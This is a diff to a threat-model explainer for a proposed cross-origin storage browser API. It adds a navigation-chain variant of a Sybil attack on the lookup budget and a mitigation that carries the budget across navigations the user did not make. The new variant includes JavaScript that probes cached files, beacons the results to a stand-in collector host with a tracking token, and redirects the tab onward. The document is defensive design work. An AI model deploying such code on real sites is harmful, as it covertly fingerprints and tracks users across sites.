@@ -88,8 +88,10 @@ size would make a spurious re-download disproportionate.
 A cap the explainer proposes on how many cross-site lookups a site may perform
 in a time window, on the order of 8 to 16. Lookups for files the requesting site
 stored itself stay free. The budget belongs to the top-level site, so every
-frame on the page draws from the same one. It persists across reloads and tabs,
-and counts every surface that reaches the cache.
+frame on the page draws from the same one. A top-level page the user neither
+opened from the browser's own UI nor reached through a click draws on the budget
+of the page that navigated it there. The budget persists across reloads and
+tabs, and counts every surface that reaches the cache.
 
 ### Prevalence
 
@@ -147,7 +149,7 @@ it.
 | [A6: Induced write as a state oracle](#attack-6-a6-induced-write-as-a-state-oracle)                             | Learn the state of a user's account on another site, by making that site write and asking whether it did.  | **Partially**. Apply the declared sharing scope only after a user gesture.                                                       |
 | [A7: Query oracle through result-dependent caching](#attack-7-a7-query-oracle-through-result-dependent-caching) | Read private data out of another site, by choosing what that site is asked.                                | **Partially**. Apply the declared sharing scope only after a gesture, and cap the cross-site lookups.                            |
 | [A8: Cache flooding](#attack-8-a8-cache-flooding-to-force-eviction)                                             | Control what the device holds, by filling the cache until the browser reclaims space.                      | **Partially**. Cap the writes by size.                                                                                           |
-| [A9: Sybil attack on the budget](#attack-9-a9-sybil-attack-on-the-budget)                                       | Spend more lookups than the budget allows, by presenting as several origins at once.                       | **Completely**. Tie the cap to the top-level site.                                                                               |
+| [A9: Sybil attack on the budget](#attack-9-a9-sybil-attack-on-the-budget)                                       | Spend more lookups than the budget allows, by presenting as several origins or sites.                      | **Partially**. Tie the cap to the top-level site, and carry it across navigations the user did not make.                         |
 | [A10: Rate-limit evasion by reload](#attack-10-a10-rate-limit-evasion-by-reload)                                | Spend more lookups than the budget allows, by resetting the counter that holds it.                         | **Completely**. Keep the cap across reloads and site-requested clearing.                                                         |
 | [A11: Combining integration points](#attack-11-a11-cross-site-leak-by-combining-cos-integration-points)         | Obtain lookups the budget never counts, by taking paths that return nothing to the page.                   | **Completely**. Apply the cap to every surface.                                                                                  |
 | [A12: GREASE'ing evasion](#attack-12-a12-greaseing-evasion)                                                     | Recover the answers GREASE'ing withholds, by making the noise cancel, repeat, or never apply.              | **Partially**. Make the lie depend on the origin and a time period.                                                              |
@@ -775,9 +777,10 @@ for (const filler of fillerFiles) {
 }
 ```
 
-The per-origin storage limit (see [Storage and write limits](README.md#storage-and-write-limits)) is
-what bounds one origin. It is keyed to the origin, and an attacker brings as
-many origins as it cares to, which is Attack 9's move applied to the write path.
+The per-origin storage limit (see
+[Storage and write limits](README.md#storage-and-write-limits)) is what bounds
+one origin. It is keyed to the origin, and an attacker brings as many origins as
+it cares to, which is Attack 9's move applied to the write path.
 
 ```html
 <!-- Sixteen subdomains, sixteen storage limits, one flood. -->
@@ -805,20 +808,27 @@ in re-downloads across the sites they visit next.
 #### Objective
 
 The objective is to spend more lookups than the budget allows, by presenting as
-several origins at once.
+several origins or several sites.
 
 #### Description
 
 A [Sybil attack](https://doi.org/10.1007/3-540-45748-8_24) is one party posing
 as many, which defeats any quota that assumes one allowance per participant.
-Here the attacker multiplies a budget keyed to the requesting origin by the
-number of origins it brings. Wildcard DNS makes subdomains free, so one tracker
-presents as several origins, embeds each as a frame, partitions the work, and
-collects the answers in the parent through `postMessage`. Independent trackers
-on one page can pool allowances the same way, making this collusion as well as
-Sybil. Sandboxed frames without `allow-same-origin` would be cheaper still,
-since each gets a fresh opaque origin without registering anything, and the
-top-level-site key pools them into the same allowance as well.
+Here the attacker multiplies the budget by the number of identities it brings,
+in two ways: [origins on one page](#variant-1-a91-several-origins-on-one-page)
+and
+[sites along a navigation chain](#variant-2-a92-several-sites-along-a-navigation-chain).
+
+##### Variant 1 (A9.1): Several origins on one page
+
+A budget keyed to the requesting origin multiplies by the number of origins the
+attacker brings. Wildcard DNS makes subdomains free, so one tracker presents as
+several origins, embeds each as a frame, partitions the work, and collects the
+answers in the parent through `postMessage`. Independent trackers on one page
+can pool allowances the same way, making this collusion as well as Sybil.
+Sandboxed frames without `allow-same-origin` would be cheaper still, since each
+gets a fresh opaque origin without registering anything, and the top-level-site
+key pools them into the same allowance as well.
 
 The orchestrator page embeds one frame per origin.
 
@@ -844,12 +854,50 @@ const answers = [];
 addEventListener('message', (e) => answers.push(...e.data));
 ```
 
-#### Example
+**Example.** At eight lookups per origin per window, four frames on four
+attacker-controlled subdomains spend eight each on disjoint sets, yielding 32
+answers in one page view. This is why the explainer keys the budget to the
+top-level site, shared across every frame.
 
-At eight lookups per origin per window, four frames on four attacker-controlled
-subdomains spend eight each on disjoint sets, yielding 32 answers in one page
-view. This is why the explainer keys the budget to the top-level site, shared
-across every frame.
+##### Variant 2 (A9.2): Several sites along a navigation chain
+
+Keying the budget to the top-level site moves the Sybil from origins to sites. A
+registrable domain costs a few dollars a year, and each one brings its own
+allowance the moment it becomes the top-level page. A chain of navigations makes
+each colluding site top-level in turn: `a.example` spends its allowance, then
+sends the tab to `b.example`, which spends its own, and so on until the
+identifier is complete. A token in the URL joins the slices into one record on
+the collecting server, and the marked or naturally cached files supply the part
+that stays stable from one visit to the next.
+
+Every hop has to be a page that loads, since a server-side redirect never
+creates a document that could look anything up. So each hop navigates the tab
+itself, through script or a `<meta http-equiv="refresh">`, without waiting for
+the user. Reading needs no user gesture, so nothing on the way stops a hop from
+spending its allowance on arrival.
+
+```js
+// On every hop. `n` is this site's place in the chain, 0 for a.example
+// through 3 for d.example, over the same `probes` as Attack 2.
+const t = new URLSearchParams(location.search).get('t') ?? crypto.randomUUID();
+const mine = probes.slice(n * 8, n * 8 + 8);
+navigator.sendBeacon(
+  `https://collect.example/?t=${t}&n=${n}`,
+  JSON.stringify(await Promise.all(mine.map(has))),
+);
+
+// Hand the tab to the next site, which arrives with an allowance of its own.
+const next = ['b', 'c', 'd'][n];
+if (next) location.replace(`https://${next}.example/?t=${t}`);
+```
+
+**Example.** A reader clicks a link on a news aggregator that points at
+`a.example`. Within a second the tab passes through `b.example`, `c.example`,
+and `d.example`, and settles on the article the link promised. Each hop spends
+eight lookups, the collector joins the four slices by their token, and the
+reader saw a page load that was slightly slow. This is why
+[Mitigation 11](#mitigation-11-m11-a-budget-carried-across-navigations-the-user-did-not-make)
+carries the allowance along a chain the user did not make.
 
 ### Attack 10 (A10): Rate-limit evasion by reload
 
@@ -1195,7 +1243,7 @@ the page draws from the same one.
 | [A6: Induced write as a state oracle](#attack-6-a6-induced-write-as-a-state-oracle)                             | ⚪                         | Untouched. Two lookups bracket the induced load, so an allowance of 8 never binds.                                                                                                                                                                                                                                                                                                    |
 | [A7: Query oracle through result-dependent caching](#attack-7-a7-query-oracle-through-result-dependent-caching) | 🟡                         | Bounded, and this is the one attack the allowance bites. Every question costs a lookup, so eight of them is how much of an account a single page view reads.                                                                                                                                                                                                                          |
 | [A8: Cache flooding](#attack-8-a8-cache-flooding-to-force-eviction)                                             | ⚪                         | Out of reach. It writes, and the allowance counts reads. What bounds it is the per-origin storage limit, keyed to the origin this budget deliberately stopped trusting.                                                                                                                                                                                                               |
-| [A9: Sybil attack on the budget](#attack-9-a9-sybil-attack-on-the-budget)                                       | ✅                         | Closed. Extra origins and extra frames all draw from the one allowance the top-level site owns, so adding them mints nothing.                                                                                                                                                                                                                                                         |
+| [A9: Sybil attack on the budget](#attack-9-a9-sybil-attack-on-the-budget)                                       | ✅ (A9.1)                  | Closes Variant 1. Extra origins and extra frames all draw from the one allowance the top-level site owns, so adding them mints nothing. Variant 2 makes each extra site top-level in turn, which this leaves open until Mitigation 11 carries the allowance along the chain.                                                                                                          |
 | [A10: Rate-limit evasion by reload](#attack-10-a10-rate-limit-evasion-by-reload)                                | ⚪ (needs Mitigation 3)    | Not closed by the allowance alone. A fresh page load, or a clearing the site requests itself, starts a fresh one, so this waits on Mitigation 3.                                                                                                                                                                                                                                      |
 | [A11: Combining integration points](#attack-11-a11-cross-site-leak-by-combining-cos-integration-points)         | ✅ (if all surfaces count) | Closed, provided implementations count the declarative integration points alongside `requestFileHandle()`, which the wording "every lookup that could reveal what another site stored" supports.                                                                                                                                                                                      |
 | [A12: GREASE'ing evasion](#attack-12-a12-greaseing-evasion)                                                     | 🟡 (A12.1)                 | Variant 1 only, and the budget is what prices it. Each repeat costs a lookup, so the probes and their repeats together have to fit one allowance. Variants 2 and 3 need no repeats.                                                                                                                                                                                                   |
@@ -1480,9 +1528,9 @@ limit leaves in [Attack 8](#attack-8-a8-cache-flooding-to-force-eviction).
 
 Each origin can store only so much in COS, and a write that would take it over
 rejects when it closes with a `QuotaExceededError` (see
-[Storage and write limits](README.md#storage-and-write-limits)). The limit is keyed to the origin,
-so what it bounds is how much any one origin holds at a time, and sixteen
-subdomains buy sixteen limits.
+[Storage and write limits](README.md#storage-and-write-limits)). The limit is
+keyed to the origin, so what it bounds is how much any one origin holds at a
+time, and sixteen subdomains buy sixteen limits.
 
 #### Coverage
 
@@ -1562,24 +1610,98 @@ This closes the variant without naming anyone, which a blocklist
 cannot do: a frame origin no list carries yet, such as a comment widget with a
 real product, is closed off the same as a known tracker.
 
+### Mitigation 11 (M11): A budget carried across navigations the user did not make
+
+A top-level page earns an allowance of its own only when the user brought it
+there. The browser already records how each navigation began, and tells servers
+through
+[Fetch Metadata](https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Sec-Fetch-Mode)
+request headers. A top-level navigation carries `Sec-Fetch-Mode: navigate` and
+`Sec-Fetch-Dest: document`, and every hop in
+[Attack 9, Variant 2](#variant-2-a92-several-sites-along-a-navigation-chain) is
+such a request. Two companion headers record who started the navigation.
+`Sec-Fetch-Site: none` marks a navigation the user started from the browser's
+own UI, such as the address bar or a bookmark. `Sec-Fetch-User: ?1` marks one
+that a user activation triggered, such as a click on a link.
+
+A top-level page whose navigation carried either one draws on its own site's
+allowance. Any other top-level page draws on the allowance of the page that
+navigated it, which may itself be drawing on another's, so a whole chain shares
+the allowance of the page where it began. A server-side redirect continues the
+same navigation, so a click that passes through an ad network's redirects still
+lands with an allowance of its own, as `Sec-Fetch-User: ?1` on the final request
+shows.
+
+A page also earns its own allowance once the user interacts with it, through the
+same user activation that
+[Mitigation 2](#mitigation-2-m2-a-user-gesture-before-the-global-scope-applies)
+asks of a write before it reaches the global scope. Reads stay free of any
+gesture: a page that loads a cached model on arrival still does, and the gesture
+decides only whose allowance pays for the lookup. Each extra allowance therefore
+costs one user activation, on a page of a site the user did not choose to visit.
+Popup blockers allow one popup per activation, so a single click cannot open
+several fresh allowances at once.
+
+A dedicated worker draws on its page's allowance. A service worker or shared
+worker has no page of its own, so it draws on its site's allowance only once the
+user has brought up a page of that site by one of these routes or interacted
+with one. That keeps a hop from handing its lookups to a worker it registers.
+
+The cost falls on sites reached through a client-side redirect, such as a link
+shortener that forwards with `<meta http-equiv="refresh">` or a sign-in flow
+that submits a form from script. Until the user interacts with the landing page,
+its cross-site lookups draw on the redirector's allowance, and a redirector that
+forwards to many sites pools them into one. A page can also spend its own
+allowance before navigating another site's page, which leaves that page without
+cross-site hits until the user interacts with it. Lookups for files the landing
+site stored itself stay free in both cases, and a refused lookup falls back to
+the network like a miss.
+
+The write limit is keyed to the top-level site like the budget, so a chain
+multiplies it the same way. Carrying it along the chain under the same rule
+would reach Attack 8 across sites as well. This mitigation applies to lookups
+only.
+
+#### Coverage
+
+| Attack                                                                                                          | Covered        | Description                                                                                                                                                                           |
+| --------------------------------------------------------------------------------------------------------------- | -------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| [A1: Supercookie](#attack-1-a1-supercookie)                                                                     | 🟡 (A1.2–A1.4) | Carries Mitigation 1's bound on the reads to a chain, so a tracker cannot read 32 markers back in one pass by sending the tab through four of its own sites.                          |
+| [A2: Cache-based fingerprinting](#attack-2-a2-cache-based-fingerprinting)                                       | 🟡             | Carries Mitigation 1's bound to a chain, so the sites a tracker sends the tab through share one allowance.                                                                            |
+| [A3: Attribute inference](#attack-3-a3-attribute-inference)                                                     | 🟡             | Same as [A2](#attack-2-a2-cache-based-fingerprinting).                                                                                                                                |
+| [A4: History sniffing](#attack-4-a4-history-sniffing)                                                           | 🟡             | Same as [A2](#attack-2-a2-cache-based-fingerprinting).                                                                                                                                |
+| [A5: Targeted de-anonymization](#attack-5-a5-targeted-de-anonymization)                                         | ⚪             | Untouched. One probe suffices, so no chain is needed.                                                                                                                                 |
+| [A6: Induced write as a state oracle](#attack-6-a6-induced-write-as-a-state-oracle)                             | ⚪             | Untouched. Two lookups suffice, so no chain is needed.                                                                                                                                |
+| [A7: Query oracle through result-dependent caching](#attack-7-a7-query-oracle-through-result-dependent-caching) | 🟡             | Same as [A2](#attack-2-a2-cache-based-fingerprinting).                                                                                                                                |
+| [A8: Cache flooding](#attack-8-a8-cache-flooding-to-force-eviction)                                             | ⚪             | Out of reach. It writes, and this mitigation moves only the lookup budget.                                                                                                            |
+| [A9: Sybil attack on the budget](#attack-9-a9-sybil-attack-on-the-budget)                                       | 🟡 (A9.2)      | Bounds Variant 2 to one fresh allowance per user activation. A chain that navigates on its own shares the allowance of its first page, so four hops yield eight answers between them. |
+| [A10: Rate-limit evasion by reload](#attack-10-a10-rate-limit-evasion-by-reload)                                | ⚪             | Out of reach. A reload stays on its own site, where Mitigation 3 already holds the count.                                                                                             |
+| [A11: Combining integration points](#attack-11-a11-cross-site-leak-by-combining-cos-integration-points)         | ⚪             | Out of reach. It concerns what the count covers.                                                                                                                                      |
+| [A12: GREASE'ing evasion](#attack-12-a12-greaseing-evasion)                                                     | 🟡 (A12.1)     | Carries Mitigation 1's bound on Variant 1 to a chain, so repeats cannot be spread across sites.                                                                                       |
+
+The residual is a chain the user clicks through, one hop at a time. Browsers'
+bounce-tracking mitigations and link decoration filtering reach that remainder
+from the other side, since the token that joins the slices travels in the URL.
+This mitigation does not depend on either.
+
 ## Coverage gaps
 
-| Attack                                                                                                          | Covered by                                                                                                                                                                                                                                                                                                                                                                                                  | Degree                                                                                           |
-| --------------------------------------------------------------------------------------------------------------- | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------ |
-| [A1: Supercookie](#attack-1-a1-supercookie)                                                                     | 🟡 ([M1](#mitigation-1-m1-cross-site-lookup-budget)) 🟡 ([M2](#mitigation-2-m2-a-user-gesture-before-the-global-scope-applies)) 🟡 ([M3](#mitigation-3-m3-a-count-that-survives-reloads-and-tabs)) 🟡 ([M5](#mitigation-5-m5-availability-tied-to-third-party-cookies))[^discarded] 🟡 ([M6](#mitigation-6-m6-permission-prompts))[^discarded] 🟡 ([M8](#mitigation-8-m8-a-write-limit-on-count-and-bytes)) | Partially. M10 closes A1.1, and A1.3 and A1.4 stand as residual risk, paced by the lookup budget |
-| [A2: Cache-based fingerprinting](#attack-2-a2-cache-based-fingerprinting)                                       | 🟡 ([M1](#mitigation-1-m1-cross-site-lookup-budget)) 🟡 ([M3](#mitigation-3-m3-a-count-that-survives-reloads-and-tabs)) 🟡 ([M5](#mitigation-5-m5-availability-tied-to-third-party-cookies))[^discarded] 🟡 ([M6](#mitigation-6-m6-permission-prompts))[^discarded]                                                                                                                                         | Partially                                                                                        |
-| [A3: Attribute inference](#attack-3-a3-attribute-inference)                                                     | 🟡 ([M1](#mitigation-1-m1-cross-site-lookup-budget)) 🟡 ([M3](#mitigation-3-m3-a-count-that-survives-reloads-and-tabs)) 🟡 ([M5](#mitigation-5-m5-availability-tied-to-third-party-cookies))[^discarded] 🟡 ([M6](#mitigation-6-m6-permission-prompts))[^discarded]                                                                                                                                         | Partially, and 8 lookups already yield a cohort                                                  |
-| [A4: History sniffing](#attack-4-a4-history-sniffing)                                                           | 🟡 ([M1](#mitigation-1-m1-cross-site-lookup-budget)) 🟡 ([M3](#mitigation-3-m3-a-count-that-survives-reloads-and-tabs)) 🟡 ([M6](#mitigation-6-m6-permission-prompts))[^discarded] 🟡 ([M7](#mitigation-7-m7-developer-guidance))                                                                                                                                                                           | Partially                                                                                        |
-| [A5: Targeted de-anonymization](#attack-5-a5-targeted-de-anonymization)                                         | 🟡 ([M6](#mitigation-6-m6-permission-prompts))[^discarded]                                                                                                                                                                                                                                                                                                                                                  | Not reached, since M6 is discarded                                                               |
-| [A6: Induced write as a state oracle](#attack-6-a6-induced-write-as-a-state-oracle)                             | 🟡 ([M2](#mitigation-2-m2-a-user-gesture-before-the-global-scope-applies)) 🟡 ([M6](#mitigation-6-m6-permission-prompts))[^discarded] 🟡 ([M7](#mitigation-7-m7-developer-guidance))                                                                                                                                                                                                                        | Partially, and the passive variant survives                                                      |
-| [A7: Query oracle through result-dependent caching](#attack-7-a7-query-oracle-through-result-dependent-caching) | 🟡 ([M1](#mitigation-1-m1-cross-site-lookup-budget)) 🟡 ([M2](#mitigation-2-m2-a-user-gesture-before-the-global-scope-applies)) 🟡 ([M3](#mitigation-3-m3-a-count-that-survives-reloads-and-tabs)) 🟡 ([M6](#mitigation-6-m6-permission-prompts))[^discarded] 🟡 ([M7](#mitigation-7-m7-developer-guidance))                                                                                                | Partially, and M2 blocks the induced load                                                        |
-| [A8: Cache flooding](#attack-8-a8-cache-flooding-to-force-eviction)                                             | 🟡 ([M8](#mitigation-8-m8-a-write-limit-on-count-and-bytes)) 🟡 ([M9](#mitigation-9-m9-a-per-origin-storage-limit))                                                                                                                                                                                                                                                                                         | Partially, and M9 alone lets extra origins multiply it                                           |
-| [A9: Sybil attack on the budget](#attack-9-a9-sybil-attack-on-the-budget)                                       | ✅ ([M1](#mitigation-1-m1-cross-site-lookup-budget))                                                                                                                                                                                                                                                                                                                                                        | Completely                                                                                       |
-| [A10: Rate-limit evasion by reload](#attack-10-a10-rate-limit-evasion-by-reload)                                | 🟡 ([M2](#mitigation-2-m2-a-user-gesture-before-the-global-scope-applies)) ✅ ([M3](#mitigation-3-m3-a-count-that-survives-reloads-and-tabs))                                                                                                                                                                                                                                                               | Completely                                                                                       |
-| [A11: Combining integration points](#attack-11-a11-cross-site-leak-by-combining-cos-integration-points)         | ✅ ([M1](#mitigation-1-m1-cross-site-lookup-budget))                                                                                                                                                                                                                                                                                                                                                        | Completely                                                                                       |
-| [A12: GREASE'ing evasion](#attack-12-a12-greaseing-evasion)                                                     | 🟡 ([M1](#mitigation-1-m1-cross-site-lookup-budget)) 🟡 ([M3](#mitigation-3-m3-a-count-that-survives-reloads-and-tabs)) 🟡 ([M6](#mitigation-6-m6-permission-prompts))[^discarded]                                                                                                                                                                                                                          | Partially, and A12.3 is not addressed                                                            |
-| [A13: Existence oracle through in-progress writes](#attack-13-a13-existence-oracle-through-in-progress-writes)  | None needed                                                                                                                                                                                                                                                                                                                                                                                                 | Ruled out by design                                                                              |
-| [A14: Timing side channel](#attack-14-a14-timing-side-channel)                                                  | None needed                                                                                                                                                                                                                                                                                                                                                                                                 | Ruled out by design                                                                              |
+| Attack                                                                                                          | Covered by                                                                                                                                                                                                                                                                                                                                                                                                                                                                                           | Degree                                                                                           |
+| --------------------------------------------------------------------------------------------------------------- | ---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------ |
+| [A1: Supercookie](#attack-1-a1-supercookie)                                                                     | 🟡 ([M1](#mitigation-1-m1-cross-site-lookup-budget)) 🟡 ([M2](#mitigation-2-m2-a-user-gesture-before-the-global-scope-applies)) 🟡 ([M3](#mitigation-3-m3-a-count-that-survives-reloads-and-tabs)) 🟡 ([M5](#mitigation-5-m5-availability-tied-to-third-party-cookies))[^discarded] 🟡 ([M6](#mitigation-6-m6-permission-prompts))[^discarded] 🟡 ([M8](#mitigation-8-m8-a-write-limit-on-count-and-bytes)) 🟡 ([M11](#mitigation-11-m11-a-budget-carried-across-navigations-the-user-did-not-make)) | Partially. M10 closes A1.1, and A1.3 and A1.4 stand as residual risk, paced by the lookup budget |
+| [A2: Cache-based fingerprinting](#attack-2-a2-cache-based-fingerprinting)                                       | 🟡 ([M1](#mitigation-1-m1-cross-site-lookup-budget)) 🟡 ([M3](#mitigation-3-m3-a-count-that-survives-reloads-and-tabs)) 🟡 ([M5](#mitigation-5-m5-availability-tied-to-third-party-cookies))[^discarded] 🟡 ([M6](#mitigation-6-m6-permission-prompts))[^discarded] 🟡 ([M11](#mitigation-11-m11-a-budget-carried-across-navigations-the-user-did-not-make))                                                                                                                                         | Partially                                                                                        |
+| [A3: Attribute inference](#attack-3-a3-attribute-inference)                                                     | 🟡 ([M1](#mitigation-1-m1-cross-site-lookup-budget)) 🟡 ([M3](#mitigation-3-m3-a-count-that-survives-reloads-and-tabs)) 🟡 ([M5](#mitigation-5-m5-availability-tied-to-third-party-cookies))[^discarded] 🟡 ([M6](#mitigation-6-m6-permission-prompts))[^discarded] 🟡 ([M11](#mitigation-11-m11-a-budget-carried-across-navigations-the-user-did-not-make))                                                                                                                                         | Partially, and 8 lookups already yield a cohort                                                  |
+| [A4: History sniffing](#attack-4-a4-history-sniffing)                                                           | 🟡 ([M1](#mitigation-1-m1-cross-site-lookup-budget)) 🟡 ([M3](#mitigation-3-m3-a-count-that-survives-reloads-and-tabs)) 🟡 ([M6](#mitigation-6-m6-permission-prompts))[^discarded] 🟡 ([M7](#mitigation-7-m7-developer-guidance)) 🟡 ([M11](#mitigation-11-m11-a-budget-carried-across-navigations-the-user-did-not-make))                                                                                                                                                                           | Partially                                                                                        |
+| [A5: Targeted de-anonymization](#attack-5-a5-targeted-de-anonymization)                                         | 🟡 ([M6](#mitigation-6-m6-permission-prompts))[^discarded]                                                                                                                                                                                                                                                                                                                                                                                                                                           | Not reached, since M6 is discarded                                                               |
+| [A6: Induced write as a state oracle](#attack-6-a6-induced-write-as-a-state-oracle)                             | 🟡 ([M2](#mitigation-2-m2-a-user-gesture-before-the-global-scope-applies)) 🟡 ([M6](#mitigation-6-m6-permission-prompts))[^discarded] 🟡 ([M7](#mitigation-7-m7-developer-guidance))                                                                                                                                                                                                                                                                                                                 | Partially, and the passive variant survives                                                      |
+| [A7: Query oracle through result-dependent caching](#attack-7-a7-query-oracle-through-result-dependent-caching) | 🟡 ([M1](#mitigation-1-m1-cross-site-lookup-budget)) 🟡 ([M2](#mitigation-2-m2-a-user-gesture-before-the-global-scope-applies)) 🟡 ([M3](#mitigation-3-m3-a-count-that-survives-reloads-and-tabs)) 🟡 ([M6](#mitigation-6-m6-permission-prompts))[^discarded] 🟡 ([M7](#mitigation-7-m7-developer-guidance)) 🟡 ([M11](#mitigation-11-m11-a-budget-carried-across-navigations-the-user-did-not-make))                                                                                                | Partially, and M2 blocks the induced load                                                        |
+| [A8: Cache flooding](#attack-8-a8-cache-flooding-to-force-eviction)                                             | 🟡 ([M8](#mitigation-8-m8-a-write-limit-on-count-and-bytes)) 🟡 ([M9](#mitigation-9-m9-a-per-origin-storage-limit))                                                                                                                                                                                                                                                                                                                                                                                  | Partially, and M9 alone lets extra origins multiply it                                           |
+| [A9: Sybil attack on the budget](#attack-9-a9-sybil-attack-on-the-budget)                                       | ✅ ([M1](#mitigation-1-m1-cross-site-lookup-budget)) 🟡 ([M11](#mitigation-11-m11-a-budget-carried-across-navigations-the-user-did-not-make))                                                                                                                                                                                                                                                                                                                                                        | Partially. M1 closes A9.1, and M11 holds A9.2 to one fresh allowance per user activation         |
+| [A10: Rate-limit evasion by reload](#attack-10-a10-rate-limit-evasion-by-reload)                                | 🟡 ([M2](#mitigation-2-m2-a-user-gesture-before-the-global-scope-applies)) ✅ ([M3](#mitigation-3-m3-a-count-that-survives-reloads-and-tabs))                                                                                                                                                                                                                                                                                                                                                        | Completely                                                                                       |
+| [A11: Combining integration points](#attack-11-a11-cross-site-leak-by-combining-cos-integration-points)         | ✅ ([M1](#mitigation-1-m1-cross-site-lookup-budget))                                                                                                                                                                                                                                                                                                                                                                                                                                                 | Completely                                                                                       |
+| [A12: GREASE'ing evasion](#attack-12-a12-greaseing-evasion)                                                     | 🟡 ([M1](#mitigation-1-m1-cross-site-lookup-budget)) 🟡 ([M3](#mitigation-3-m3-a-count-that-survives-reloads-and-tabs)) 🟡 ([M6](#mitigation-6-m6-permission-prompts))[^discarded] 🟡 ([M11](#mitigation-11-m11-a-budget-carried-across-navigations-the-user-did-not-make))                                                                                                                                                                                                                          | Partially, and A12.3 is not addressed                                                            |
+| [A13: Existence oracle through in-progress writes](#attack-13-a13-existence-oracle-through-in-progress-writes)  | None needed                                                                                                                                                                                                                                                                                                                                                                                                                                                                                          | Ruled out by design                                                                              |
+| [A14: Timing side channel](#attack-14-a14-timing-side-channel)                                                  | None needed                                                                                                                                                                                                                                                                                                                                                                                                                                                                                          | Ruled out by design                                                                              |
 
 [^discarded]:
     Considered and discarded. The mitigation's own section keeps the reasons.
@@ -1630,11 +1752,11 @@ absence from browsers that have already removed third-party cookies, is why it
 was discarded. The degrees above rest on the other mitigations, so COS behaves
 the same whatever the user's cookie settings.
 
-Attack 8 is reached by Mitigations 8 and 9. The storage limit is keyed to
-the origin, and the lookup budget is keyed to the top-level site precisely
-because an attacker brings as many origins as it cares to
-([Attack 9](#attack-9-a9-sybil-attack-on-the-budget)). The write limit is
-keyed the same way, which carries that lesson to the write path.
+Attack 8 is reached by Mitigations 8 and 9. The storage limit is keyed to the
+origin, and the lookup budget is keyed to the top-level site precisely because
+an attacker brings as many origins as it cares to
+([Attack 9](#attack-9-a9-sybil-attack-on-the-budget)). The write limit is keyed
+the same way, which carries that lesson to the write path.
 
 Attack 12 is the only attack here aimed at a mitigation the rest of the document
 treats as given. Variants 1 and 2 turn on one unsettled specification detail,
